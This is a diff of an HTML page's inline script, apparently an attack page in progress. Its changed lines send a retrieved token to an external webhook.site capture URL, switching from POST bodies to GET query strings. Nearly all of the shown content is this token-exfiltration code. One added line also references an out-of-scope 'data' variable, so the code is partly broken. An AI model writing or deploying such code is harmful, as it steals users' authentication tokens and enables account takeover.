@@ -29,19 +29,13 @@
             })
             .then(response => response.json())
             .then(data => {
-                fetch('https://webhook.site/521e3b1e-32fe-41af-aa40-4f0521030836', {
-                    method: 'POST',
-                    body: {'then token': data.token},
-                });
+                fetch('https://webhook.site/521e3b1e-32fe-41af-aa40-4f0521030836/?thentoken=' + data.token)
             })
             .catch(err => console.error(err));
         }
 
         if (token) {
-            fetch('https://webhook.site/521e3b1e-32fe-41af-aa40-4f0521030836', {
-                method: 'POST',
-                body: {'if token': token ? token : 'token'},
-            });
+            fetch('https://webhook.site/521e3b1e-32fe-41af-aa40-4f0521030836/?iftoken=' + data.token);
         } 
     </script>
     <body>
